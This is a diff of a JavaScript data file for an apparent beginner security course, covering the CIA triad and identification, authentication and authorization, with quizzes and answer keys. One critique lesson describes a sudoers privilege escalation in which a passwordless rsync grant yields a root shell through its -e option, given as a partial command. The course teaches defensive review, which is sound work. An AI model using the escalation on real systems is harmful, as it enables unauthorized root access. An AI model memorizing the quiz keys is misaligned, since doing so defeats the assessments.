@@ -1,475 +1,2106 @@
 /* ===== Level 1 · Foundations ===== */
 "use strict";
 SEC_LEVELS.push({
-  id: "l1", num: 1, name: "Foundations", tag: "Beginner",
-  modules: [
+  "id": "l1",
+  "num": 1,
+  "name": "Foundations",
+  "tag": "Beginner",
+  "modules": [
     {
-      id: "fundamentals",
-      title: "Security Fundamentals",
-      code: "FND",
-      skill: "Classify a real incident finding as a confidentiality, integrity, or availability failure and name the control family that addresses it",
-      blurb: "The vocabulary every later module assumes: triad, AAA, risk, and the control families.",
-      tags: "cia triad aaa authentication authorization identification risk threat vulnerability controls administrative technical physical",
-      subs: [
+      "id": "fundamentals",
+      "title": "Security Fundamentals",
+      "code": "FND",
+      "skill": "Classify a real incident finding as a confidentiality, integrity, or availability failure and name the control family that addresses it",
+      "blurb": "The vocabulary every later module assumes: triad, AAA, risk, and the control families.",
+      "tags": "cia triad aaa authentication authorization identification risk threat vulnerability controls administrative technical physical",
+      "subs": [
         {
-          id: "cia", title: "The CIA triad", mins: 10,
-          puzzle: {"q":"The nightly backup finished green at 04:11 and the offsite copy verified clean. Yet when ransomware struck at noon, the backup was useless as a restore point. What did the 04:11 line already admit?\n04:11  backup: nightly job copied the corrupt sdb image offsite","hint":"A copy is only as good as its source. What state was /dev/sdb in four minutes earlier?","answer":"The backup faithfully copied already-corrupt data — the disk began failing at 04:02 and RAID dropped it at 04:03. Verification confirms the copy matches the source, not that the source was correct. Integrity is about the bytes being right, and this lesson trains you to ask that question at every hop."},
-          analogy: {"model":"Think of the triad as a home: curtains on the windows are confidentiality, a tamper-seal on the fridge is integrity, and having two working exits is availability. A real burglary usually damages more than one of these at once.","breaks":"A house is static: curtains cannot also make the food unsafe. In real systems one event cascades across all three legs — the same ransomware exposes your data, alters it, and blocks access — so the triad is a classification lens you apply to findings, not three separate rooms an attacker must enter one at a time."},
-          practice: {"worked":"Take the artifact's 04:15 line: 'app01 rsync: payroll-2026-05.csv changed on disk, size -240'. Narrate the classification: (1) The signal is an unexplained size change during sync — data differs from what it should be, which points at integrity first. (2) Ask the follow-up the triad demands: can we tell WHAT changed? A size delta without a checksum says 'changed', not 'what changed' — that gap is itself a finding. (3) Rule out the costume: the file is still reachable, so this is not availability. Classification done: primary failure is integrity, and the ticket should demand a checksum or diff as the next action.","step2":"Now the 05:30 line: 'mail: pay-summary-q1.csv sent to all-staff@ (2200 rcpts)'. Two classification questions are already answered — the file exists and nothing was edited. Complete only the final step: which leg failed, and what one-word property of the event proves it?","step2sol":"Confidentiality — the proof is 'audience': 2,200 recipients against an intended payroll audience. Over-disclosure with zero modification is the signature of a confidentiality finding.","step3":"Half-done triage: you have classified the 04:03 RAID loss as availability. Finish the response: name the two checks that decide whether availability is truly restored by end of day, and state which triad leg each check protects.","step3sol":"(1) Rebuild the mirror from the surviving disk — restores availability, but on possibly corrupt data. (2) Verify the rebuilt volume against a pre-failure copy with checksums — protects the integrity of what availability just brought back. The pair shows why an availability fix always needs an integrity check behind it.","blank":"You are handed INC-2026-0412 cold, with no notes. In four sentences, produce the triage: classify each of the three findings by its primary triad leg, name the one line of evidence that justifies each label, and state which finding you would escalate first if you could only pick one — with the reason."},
-          critique: {"brief":"A teammate wrote the team's new incident-classification runbook. One line will quietly mislabel half your incidents.","code":"INC RUNBOOK v2 - classification rules\n1. Data changed without approval ....... integrity\n2. Service unreachable for users ....... availability\n3. Data seen by anyone unintended ..... confidentiality\n4. If several apply, mark ONLY the first rule that matches\n   and close classification - one label per incident,\n   keeps the metrics clean","fix":"Rule 4 is the flaw: it assumes one incident carries one label, but the artifact's own ticket shows all three — RAID loss (availability), shrunken payroll file (integrity), mass mail (confidentiality). Forcing a single label hides two findings and poisons the very metrics the rule was meant to keep clean. The assumption that broke it: the labels are mutually exclusive categories rather than independent questions. Fix: classify every leg that applies, name the primary failure for triage, and record the rest as secondary findings."},
-          intro: `<p>Every security decision answers one of three questions: can unauthorized people <strong>see</strong> this (confidentiality), can anyone <strong>change</strong> it undetected (integrity), and can the right people <strong>reach</strong> it (availability). Real incidents usually break more than one leg at once, so triage starts by naming the primary failure. The triad is only useful when you can point at the exact line in a ticket that proves each claim.</p>`,
-          explain: `<div class="explain"><h4>The problem it solves</h4><p>Security work needs a shared vocabulary for saying what went wrong. The CIA triad — confidentiality, integrity, availability — is that vocabulary: every control, incident, and policy ultimately protects one of the three. Confidentiality keeps data visible only to intended parties. Integrity guarantees data is exactly what it should be, with unauthorized change detectable. Availability guarantees the right people can reach the system when they need it. Without the triad, a failed disk, a shrunken file, and a misdirected email read as three unrelated annoyances instead of one incident with three findings.</p><h4>How each property fails in practice</h4><ul><li>Confidentiality breaks by over-broad disclosure: a misconfigured bucket, a reply-all with payroll attached, a shared credential that leaked.</li><li>Integrity breaks through unauthorized or accidental modification: a file that changed mid-sync, an edited log, a payment record altered without approval. Detection matters as much as prevention — an unnoticed change is worse than a noticed one.</li><li>Availability breaks through outage and destruction: disk failure, ransomware that encrypts shares, a DDoS, or a backup that was never restore-tested.</li></ul><h4>Beyond the triad: non-repudiation and the Parkerian hexad</h4><p>The triad is a simplification. Non-repudiation — proof that a specific party performed an action, usually signatures plus audit logs — is often named as a fourth property; without it a user can simply deny having sent the transaction. Don Parker proposed six properties: the classic three plus possession or control (physical custody of an asset, distinct from confidentiality), authenticity (the data genuinely originates from its claimed source), and utility (the data is in a form its consumer can use). Encrypted data whose key was lost is confidential but has no utility. Exams love asking which Parkerian property the triad omits — possession is the usual intended answer.</p><h4>Pitfalls and exam traps</h4><ul><li>Classify by the primary failure, not every touched property: ransomware is primarily availability, with integrity and confidentiality as secondary effects.</li><li>Encryption protects confidentiality, not integrity by itself — unauthenticated modes can be mangled undetected; use authenticated modes when integrity matters.</li><li>A backup is an availability and integrity control only if the source was healthy and restores are tested; it faithfully preserves corrupt bytes too.</li><li>Naming the wrong property sends the fix to the wrong control family — that misrouting, not the wording, is what graders penalize.</li></ul></div>`,
-          simple: { title: "See it, change it, reach it", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="40" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="135" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">CONFIDENTIAL</text><rect x="265" y="40" width="190" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">UNCHANGED</text><rect x="490" y="40" width="190" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="585" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">REACHABLE</text></svg>` },
-          artifact: {
-            caption: "incident INC-2026-0412 — storage outage, three findings",
-            type: "table",
-            body: `INC-2026-0412 · opened 2026-05-12 · severity SEV-2 · system: pgsql01\n----------------------------------------------------------------\n04:02  smartd[812]: device /dev/sdb FAILED, pending sector 4821   <span class="cm"># raw disk errors</span>\n04:03  kernel: md/raid1: md0 Disk failure on sdb, disabling       <span class="hl"># one disk took the volume down</span>\n04:11  backup: nightly job copied the corrupt sdb image offsite   <span class="cm"># backup of a corrupt source</span>\n04:15  app01 rsync: payroll-2026-05.csv changed on disk, size -240 <span class="err"># file shrank during sync</span>\n05:30  mail: pay-summary-q1.csv sent to all-staff@ (2200 rcpts)    <span class="cm"># distribution slip</span>`,
-            notes: `<p><span class="an">Read</span>Three distinct failures in one ticket: the RAID loss is <strong>availability</strong>, the shrunken payroll file is <strong>integrity</strong> (changed without approval), and the all-staff mail is <strong>confidentiality</strong>. The backup copying the corrupt image is the detail most triage notes miss — it faithfully preserved the wrong bytes.</p>`,
+          "id": "cia",
+          "title": "The CIA triad",
+          "mins": 10,
+          "puzzle": {
+            "q": "The nightly backup finished green at 04:11 and the offsite copy verified clean. When ransomware hit at noon, the backup was still useless. What did the 04:11 line already give away?\n04:11  backup: nightly job copied the corrupt sdb image offsite",
+            "hint": "A backup only copies what is on disk. What happened to /dev/sdb a few minutes earlier?",
+            "answer": "The backup copied data that was already corrupt. The disk started failing at 04:02 and the storage array (RAID) dropped it at 04:03. Verification only checks that the copy matches the source, not that the source was healthy. Integrity is about keeping data accurate at every step."
           },
-          diagram: {
-            title: "One incident, three triad failures",
-            svg: `<svg viewBox="0 0 720 180" role="img" xmlns="http://www.w3.org/2000/svg"><rect x="260" y="10" width="200" height="30" fill="none" stroke="hsl(217 32% 30%)"/><text x="360" y="30" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">INC-2026-0412</text><line x1="300" y1="40" x2="120" y2="70" stroke="hsl(217 32% 30%)"/><line x1="360" y1="40" x2="360" y2="70" stroke="hsl(217 32% 30%)"/><line x1="420" y1="40" x2="600" y2="70" stroke="hsl(217 32% 30%)"/><rect x="20" y="70" width="200" height="70" fill="none" stroke="hsl(217 32% 30%)"/><text x="120" y="98" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Availability</text><text x="120" y="120" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">raid1 disk loss 04:03</text><rect x="260" y="70" width="200" height="70" fill="none" stroke="hsl(142 76% 36%)"/><text x="360" y="98" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="12">Integrity</text><text x="360" y="120" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">payroll.csv size -240</text><rect x="500" y="70" width="200" height="70" fill="none" stroke="hsl(217 32% 30%)"/><text x="600" y="98" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="12">Confidentiality</text><text x="600" y="120" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">all-staff mail 05:30</text></svg>`,
+          "analogy": {
+            "model": "Think of the triad like a house: curtains on the windows are confidentiality, a tamper seal on the fridge is integrity, and two working doors are availability. A break-in often damages more than one at once.",
+            "breaks": "A house has separate parts: opening curtains does not spoil the food. In real IT systems, one event can hit all three at once. Ransomware steals data (confidentiality), encrypts files (integrity), and locks users out (availability). Use the triad as a checklist for findings, not as three separate walls."
           },
-          recall: `C = who can see it, I = who can change it undetected, A = who can reach it. One incident can hit all three; name the primary failure first.`,
-          quiz: [
-            { q: "The incident ticket shows the nightly backup job copied the corrupt disk image to the offsite vault before anyone noticed the failure. Which triad property did the backup step itself fail to protect?", o: ["Availability — the offsite vault was unreachable during the copy window", "Integrity — the backup faithfully preserved corrupt bytes, so the copy is not trustworthy", "Confidentiality — the backup transferred data over an unencrypted link", "Non-repudiation — nobody signed the backup manifest before shipping"], a: 1, why: "A backup is an integrity control only if its source is verified; here it propagated the corruption, so the copy inherits the failure instead of rescuing it.", d: {"0":"Tempting because the vault did accept the copy — but nothing in the scenario says the vault was unreachable; the copy succeeded. The failure is in WHAT was copied, not whether it arrived.","2":"Tempting because backups are transfers and transfers invite confidentiality worries — but the artifact never says the link was unencrypted. Reread the timestamps: the corruption predates the copy by eight minutes.","3":"Tempting because a signed manifest sounds rigorous — but a signature proves who shipped the copy, not that its bytes were correct. The flaw predates any signing."} },
-            { q: "In the artifact, the 05:30 mail sent the Q1 payroll summary to an all-staff list of 2,200 recipients. How do you classify that finding?", o: ["Availability — the mail server queue was overloaded by the send", "Integrity — any of the 2,200 recipients might have altered the attached CSV", "Confidentiality — payroll data reached far more people than its intended audience", "Accounting — the mail log shows who sent it, which closes the finding"], a: 2, why: "Over-broad disclosure is a confidentiality failure; the recipients did not change anything, so integrity is untouched.", d: {"0":"Tempting because a 2,200-recipient send does stress a queue — but that load is trivial for a mail server and incidental to the finding. Classify by what was disclosed, not by side effects on infrastructure.","1":"Tempting because any recipient COULD have altered the file — but the artifact gives no evidence that anyone did. Speculative integrity is not a finding; the disclosure already happened.","3":"Tempting because the log does name the sender — but accounting answers who sent it, not who should have received it. A complete audit trail of an over-broad disclosure is still an over-broad disclosure."} },
-            { q: "You are asked to map three controls — a data-center door lock, a nightly offsite backup, and a weekly restore test — to the triad. Which property do all three primarily serve?", o: ["Confidentiality — all three restrict who can reach the data", "Integrity — all three detect unauthorized changes to media", "Availability — all three keep data reachable through loss or damage", "They protect different properties and cannot share one label"], a: 2, why: "Door locks and restore-tested backups exist so the system survives physical loss; restricting reading or detecting edits is a side effect at most.", d: {"0":"Tempting because locks do restrict access — but a door lock decides who may ENTER, not who may read data. Follow what the control physically or logically prevents.","1":"Tempting because restore tests do compare data — but none of the three controls exists primarily to detect edits; backups predate the edit question entirely.","3":"Tempting because refusing to choose feels safe — but every control has a primary property, and 'all of the above' usually means the mechanism that does the stopping has not been identified yet."} },
-            {"q":"A new finding arrives: the company archive of customer records is fully AES-256 encrypted and perfectly confidential — but the only passphrase holder left the company and the passphrase is gone. Using today's vocabulary beyond the basic triad, what is the precise finding?","o":["Confidentiality — too many people might now recover the archive","Availability — the archive cannot be reached by anyone, including its owners","Utility — the data is intact and secret but exists in a form no consumer can use","Integrity — the archive may have been altered since it was encrypted"],"a":2,"why":"The Parkerian hexad names this exactly: confidentiality and integrity are intact, availability is at most secondarily degraded, and the defining loss is utility — data in a form its consumer cannot use. Encrypted data whose key is lost is the textbook utility failure.","d":{"0":"Tempting because 'locked away' feels like a confidentiality story — but confidentiality is INTACT here: nobody unauthorized can read it either. The problem is that nobody authorized can; check who is locked out before naming the leg.","1":"Tempting because 'cannot be reached' is availability's signature — but the classic availability failure is outage or destruction of the system, and the data exists perfectly. Name the property that actually broke: usable form.","3":"Tempting because 'we cannot read it' must mean it changed — but nothing suggests alteration; encryption preserves integrity trivially. Lost access is not lost correctness, and the hexad has a word for exactly this gap."}},
-          ],
+          "practice": {
+            "worked": "Look at the 04:15 line: 'app01 rsync: payroll-2026-05.csv changed on disk, size -240'. Step 1: The file shrank unexpectedly during a sync (rsync copies files between servers). Unexplained changes point to integrity. Step 2: Notice we only know the size changed, not which rows changed. That missing detail is why we need a checksum (a file fingerprint). Step 3: The file is still online, so availability is not the main issue. Result: primary failure is integrity.",
+            "step2": "Now look at the 05:30 line: 'mail: pay-summary-q1.csv sent to all-staff@ (2200 rcpts)'. The file is still reachable and nobody edited it. Which CIA leg failed, and what detail in that line proves it?",
+            "step2sol": "Confidentiality failed. The proof is the audience: 2,200 all-staff recipients received a payroll file meant for a small group, with no change to the file itself.",
+            "step3": "You already marked the 04:03 RAID disk failure as an availability issue. Name two follow-up checks needed to confirm the system is truly healthy again, and say which CIA leg each check covers.",
+            "step3sol": "1) Rebuild the RAID mirror from the healthy disk to restore availability. 2) Compare checksums on the rebuilt files against a known-good copy to verify integrity. Fixing availability without checking integrity can bring back corrupt data.",
+            "blank": "Read ticket INC-2026-0412 from top to bottom. In three or four short sentences, label each of the three findings (C, I, or A), cite the timestamp that proves each one, and say which one you would fix first and why."
+          },
+          "critique": {
+            "brief": "A teammate wrote a new incident classification rulebook. One rule will quietly hide half your findings.",
+            "code": "INC RUNBOOK v2 - classification rules\n1. Data changed without approval ....... integrity\n2. Service unreachable for users ....... availability\n3. Data seen by anyone unintended ..... confidentiality\n4. If several apply, mark ONLY the first rule that matches\n   and close classification - one label per incident,\n   keeps the metrics clean",
+            "fix": "Rule 4 is the bug. It forces one label per incident, even though one event can break all three legs (just like our ticket had disk loss, a shrunk payroll file, and a mass email). Stopping at the first match hides real findings and skews your metrics. Fix: label the primary failure for triage, and still record every secondary failure."
+          },
+          "intro": "<p>Every security question comes down to three goals: can the wrong people <strong>see</strong> the data (confidentiality), can anyone <strong>change</strong> it without detection (integrity), and can the right people <strong>reach</strong> it when needed (availability). Real incidents often break more than one at the same time, so you start by naming the main failure and pointing to the exact log line that proves it.</p>",
+          "explain": "<div class=\"explain\"><h4>Why the triad exists</h4><p>Security teams need a simple way to describe what broke. The <strong>CIA triad</strong> gives you three clear buckets: <strong>Confidentiality</strong> keeps data hidden from unauthorized people. <strong>Integrity</strong> keeps data accurate and flags unauthorized changes. <strong>Availability</strong> keeps systems and files reachable when authorized users need them. Without these three labels, a failing disk, a shrinking file, and a bad email look like random bugs instead of parts of one incident.</p><h4>How each one breaks</h4><ul><li><strong>Confidentiality</strong> breaks when data leaks to the wrong audience: a public cloud bucket, a payroll file emailed to all staff, or a stolen password.</li><li><strong>Integrity</strong> breaks when data changes without approval: a file corrupted during a copy, an edited log, or a modified bank record. Spotting the change matters as much as blocking it.</li><li><strong>Availability</strong> breaks when users cannot reach a system: a dead hard drive, ransomware locking shared folders, a denial-of-service attack, or a backup that fails to restore.</li></ul><h4>Extra terms you will see on exams</h4><p>Two extensions show up often in security courses. <strong>Non-repudiation</strong> means proving who took an action (using digital signatures and audit logs) so they cannot deny it later. The <strong>Parkerian hexad</strong> adds three more ideas to CIA: <strong>possession</strong> (physical control of a device or file), <strong>authenticity</strong> (proof the data came from its claimed source), and <strong>utility</strong> (the data is still usable). If you encrypt a file and lose the key, it stays confidential, but it loses utility.</p><h4>Common traps</h4><ul><li>Pick the <strong>primary</strong> failure first. Ransomware mainly breaks availability, even if it also touches integrity and confidentiality.</li><li>Encryption protects confidentiality, not integrity by itself. Without an integrity check (like a checksum or authenticated encryption), someone can still alter ciphertext.</li><li>Backups only protect availability and integrity if the source was clean and you actually test restores.</li></ul></div>",
+          "simple": {
+            "title": "See it, change it, reach it",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"40\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"135\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">CONFIDENTIAL</text><rect x=\"265\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"360\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">UNCHANGED</text><rect x=\"490\" y=\"40\" width=\"190\" height=\"60\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"585\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">REACHABLE</text></svg>"
+          },
+          "artifact": {
+            "caption": "incident INC-2026-0412: storage outage, three findings",
+            "type": "table",
+            "body": "INC-2026-0412 · opened 2026-05-12 · severity SEV-2 · system: pgsql01\n----------------------------------------------------------------\n04:02  smartd[812]: device /dev/sdb FAILED, pending sector 4821   <span class=\"cm\"># raw disk errors</span>\n04:03  kernel: md/raid1: md0 Disk failure on sdb, disabling       <span class=\"hl\"># one disk took the volume down</span>\n04:11  backup: nightly job copied the corrupt sdb image offsite   <span class=\"cm\"># backup of a corrupt source</span>\n04:15  app01 rsync: payroll-2026-05.csv changed on disk, size -240 <span class=\"err\"># file shrank during sync</span>\n05:30  mail: pay-summary-q1.csv sent to all-staff@ (2200 rcpts)    <span class=\"cm\"># distribution slip</span>",
+            "notes": "<p><span class=\"an\">Read</span>Three distinct failures in one ticket: the RAID loss is <strong>availability</strong>, the shrunken payroll file is <strong>integrity</strong> (changed without approval), and the all-staff mail is <strong>confidentiality</strong>. The backup copying the corrupt image is the detail most triage notes miss: it faithfully preserved the wrong bytes.</p>"
+          },
+          "diagram": {
+            "title": "One incident, three triad failures",
+            "svg": "<svg viewBox=\"0 0 720 180\" role=\"img\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"260\" y=\"10\" width=\"200\" height=\"30\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"30\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">INC-2026-0412</text><line x1=\"300\" y1=\"40\" x2=\"120\" y2=\"70\" stroke=\"hsl(217 32% 30%)\"/><line x1=\"360\" y1=\"40\" x2=\"360\" y2=\"70\" stroke=\"hsl(217 32% 30%)\"/><line x1=\"420\" y1=\"40\" x2=\"600\" y2=\"70\" stroke=\"hsl(217 32% 30%)\"/><rect x=\"20\" y=\"70\" width=\"200\" height=\"70\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"120\" y=\"98\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">Availability</text><text x=\"120\" y=\"120\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">raid1 disk loss 04:03</text><rect x=\"260\" y=\"70\" width=\"200\" height=\"70\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"360\" y=\"98\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"12\">Integrity</text><text x=\"360\" y=\"120\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">payroll.csv size -240</text><rect x=\"500\" y=\"70\" width=\"200\" height=\"70\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"600\" y=\"98\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">Confidentiality</text><text x=\"600\" y=\"120\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">all-staff mail 05:30</text></svg>"
+          },
+          "recall": "C = who can see it, I = who can change it undetected, A = who can reach it. One incident can break all three, so name the main failure first.",
+          "quiz": [
+            {
+              "q": "The nightly backup copied the corrupt disk image to the offsite vault before anyone noticed the disk failure. Which CIA property did the backup step fail to protect?",
+              "o": [
+                "Availability: the offsite vault was unreachable during the copy window",
+                "Integrity: the backup copied corrupt bytes, so the saved copy cannot be trusted",
+                "Confidentiality: the backup sent data over an unencrypted network link",
+                "Non-repudiation: nobody signed the backup manifest before shipping"
+              ],
+              "a": 1,
+              "why": "A backup only preserves integrity when the source data is healthy. Copying corrupt bytes creates a corrupt backup.",
+              "d": {
+                "0": "The backup job finished and the vault accepted the copy, so availability of the vault was not the problem.",
+                "2": "Nothing in the ticket says the transfer was unencrypted. The failure happened when corrupt disk data was copied.",
+                "3": "Signing the manifest proves who ran the backup, not that the underlying bytes were healthy."
+              }
+            },
+            {
+              "q": "At 05:30, an email sent the Q1 payroll summary to an all-staff list of 2,200 people. How should you classify this finding?",
+              "o": [
+                "Availability: the mail server queue was slowed down by 2,200 recipients",
+                "Integrity: one of the 2,200 recipients might edit the attached CSV",
+                "Confidentiality: payroll data reached far more people than intended",
+                "Accounting: the mail log shows who sent it, so the issue is closed"
+              ],
+              "a": 2,
+              "why": "Sending sensitive data to unauthorized recipients is a textbook confidentiality failure.",
+              "d": {
+                "0": "Sending one email to 2,200 internal users is routine load and did not take the mail server offline.",
+                "1": "The ticket shows no evidence that anyone altered the file; the actual harm was unauthorized viewing.",
+                "3": "Knowing who sent the email helps you investigate, but it does not undo the data leak."
+              }
+            },
+            {
+              "q": "You need to map three controls to one primary CIA leg: a server-room door lock, a nightly offsite backup, and a weekly restore test. Which leg fits all three?",
+              "o": [
+                "Confidentiality: all three stop unauthorized people from reading data",
+                "Integrity: all three detect unauthorized changes to files",
+                "Availability: all three keep systems and data reachable after loss or damage",
+                "None: they have nothing in common and cannot share a primary goal"
+              ],
+              "a": 2,
+              "why": "Physical protection against hardware theft or damage, offsite backups, and tested restores all work together to keep data reachable.",
+              "d": {
+                "0": "Backups and restore tests are built for recovery, not for hiding data from unauthorized readers.",
+                "1": "Door locks and backups do not primarily check whether file contents were silently altered.",
+                "3": "While controls can support secondary goals, all three here directly protect your ability to keep or recover access."
+              }
+            },
+            {
+              "q": "A company encrypts its customer archive with strong AES-256 encryption, then permanently loses the decryption key. Under the Parkerian hexad, which property was lost?",
+              "o": [
+                "Confidentiality: outsiders can now read the archive",
+                "Availability: the file disappeared from the server",
+                "Utility: the data is intact and secret, but nobody can use it",
+                "Integrity: the archive bytes were altered after encryption"
+              ],
+              "a": 2,
+              "why": "Utility means data is in a usable form. Without the key, encrypted data is still intact and confidential, just unusable.",
+              "d": {
+                "0": "Confidentiality is still intact because nobody without the key can read the encrypted data.",
+                "1": "The file is still stored and reachable on disk; the issue is that its encrypted format is no longer usable.",
+                "3": "Losing a key does not modify the stored bytes, so integrity is untouched."
+              }
+            }
+          ]
         },
         {
-          id: "aaa", title: "Identification, authentication & authorization", mins: 12,
-          puzzle: {"q":"An admin locked down a service account by setting its shell to /usr/sbin/nologin, then watched auth.log the next morning:\nMay 13 02:00:01 app01 sudo: svc_backup : TTY=unknown ; PWD=*** ; USER=root ; COMMAND=/usr/bin/rsync\nWhy did the lockdown change nothing?","hint":"The shell gate is checked by login programs. Which program ran at 02:00:01, and does it ever ask the account's shell for permission?","answer":"sudo spawned its own process as root and consulted sudoers — it never consulted the account's shell, which only gates interactive logins. The AAA lesson in one line: each gate is a separate mechanism, and hardening one gate does nothing to the others. This lesson maps all three gates so you never harden the wrong one."},
-          analogy: {"model":"AAA is a nightclub: identification is telling the bouncer your name, authentication is showing the ID that proves it, and authorization is the list that says your name reaches the VIP area but not the office upstairs.","breaks":"In a club the ID check and the list check happen once, by the same person, at the same door. In systems the gates repeat at different layers — proving yourself to SSH does not re-prove you to sudo, and being 'inside the building' says nothing about which commands you may run. Over-extending the analogy makes people think one checkpoint covers the whole night."},
-          practice: {"worked":"Take the artifact's 09:14:18 line: 'sudo: svc_backup : command not allowed ; TTY=pts/1 ; COMMAND=/usr/bin/systemctl restart nginx'. Narrate the gate analysis: (1) Find the proof event — sshd accepted a publickey at 09:14:02, so authentication passed long before this line. (2) Read the denial's vocabulary: 'command not allowed' is sudoers language, not PAM language — an authorization decision. (3) Therefore the fix is a sudoers edit, and any time spent resetting passwords or keys is debugging the wrong gate. Signal to memorize: 'authentication failure' lines name PAM; 'command not allowed' lines name policy.","step2":"Now the 09:14:10 line: 'sudo: pam_unix(sudo:auth): authentication failure; user=svc_backup'. Authentication already passed at the SSH layer — so which gate failed here, and what exactly was presented and rejected?","step2sol":"The sudo re-authentication gate: PAM checked the password typed at the sudo prompt and it was wrong. SSH's earlier key proof does not carry into sudo — every privilege escalation re-runs its own authentication unless NOPASSWD skips it.","step3":"Half-done: you have decided the 09:14:18 denial is authorization and the 09:14:10 line is authentication. Finish the analysis: name the file each fix belongs in, and give the one command that previews an account's effective grants before anything is edited.","step3sol":"The authentication fix lives in PAM configuration or the account's credential state — not sudoers. The authorization fix lives in /etc/sudoers or /etc/sudoers.d/, edited only through visudo. Preview: sudo -l -U svc_backup prints the effective rule set with no edits and no risk.","blank":"You are given one hour of auth.log containing 12 'authentication failure' lines and 3 'command not allowed' lines for the same user. In three sentences, write the triage: what each line type tells you about the account's credentials versus its permissions, which pattern you would escalate, and why one of them may be ordinary operator error rather than attack."},
-          critique: {"brief":"A teammate wrote this sudoers entry so the backup account can fetch backups 'safely'. One assumption in the comment will surface as a privilege-escalation finding.","code":"# /etc/sudoers.d/svc_backup - reviewed and approved by ops\nsvc_backup ALL=(root) NOPASSWD: /usr/bin/rsync\n# note: rsync only copies files, it cannot run commands,\n# so this is safe to leave passwordless","fix":"The flaw is the comment's assumption: rsync's -e / --rsh option makes it execute a program of the caller's choosing, so 'sudo rsync -e \"sh -c ...\" ...' is a root shell under this grant. The assumption that broke it: 'the binary copies files, therefore it only copies files' — any binary that can spawn processes widens its own grant. Fix: pin the exact argument list if the sudo version supports it, or wrap rsync in a restricted configuration, and confirm the effective grant with sudo -l."},
-          intro: `<p><strong>Identification</strong> is who you claim to be (a username), <strong>authentication</strong> is proving it (a password, key, or token), and <strong>authorization</strong> is what that identity may do once proven. Log lines make the distinction concrete: PAM handles the proof, sudo policy decides what the proven identity may run. Confusing the two sends you debugging the wrong system.</p>`,
-          explain: `<div class="explain"><h4>What it is and the problem it solves</h4><p>AAA splits the question of who you are and what you may do into distinct, individually auditable gates. Identification is the claim: a username, a badge number, a certificate subject. Authentication is proof of the claim. Authorization is the policy decision about what the proven identity may do. Accounting records what happened. Splitting them matters because each gate fails differently and lives in a different system: a wrong password is a PAM failure, a denied command is a sudoers failure, and debugging the wrong gate burns an outage window.</p><h4>Authentication factors</h4><ul><li>Something you know: passwords and PINs. Cheap, universally supported, phishable, and reused across sites.</li><li>Something you have: hardware security keys, TOTP apps, smart cards. Resistant to phishing when the protocol binds the challenge to the real origin.</li><li>Something you are: fingerprints and face. Convenient, privacy-sensitive, and impossible to rotate once leaked.</li></ul><p>MFA means two different factor types, not two passwords in a row. A password plus a TOTP code is MFA; a password plus a security question is not.</p><h4>Authorization models and accounting</h4><p>Authorization answers what, not who. Unix answers per-object (file bits, sudoers rules); large environments centralize it with AAA protocols — RADIUS for network devices, TACACS+ when per-command authorization matters, Kerberos for ticket-based single sign-on. Accounting closes the loop: every sudo invocation, VPN session, and API call should leave a record of user, target identity, and action. Without accounting, authentication and authorization happened in an evidentiary void.</p><h4>Pitfalls and exam traps</h4><ul><li>An authentication failure line means bad proof was presented; a command-not-allowed line means good proof, denied permission. The fix lives in completely different files.</li><li>Accepting an SSH key proves possession of the key, not knowledge of a password — log lines show which factor was used, and that distinction is evidence.</li><li>Authorization is evaluated after authentication, never before: policy engines assume the identity is proven.</li><li>Do not call an over-broad permission an authentication problem — the identity was fine, the policy was not.</li></ul></div>`,
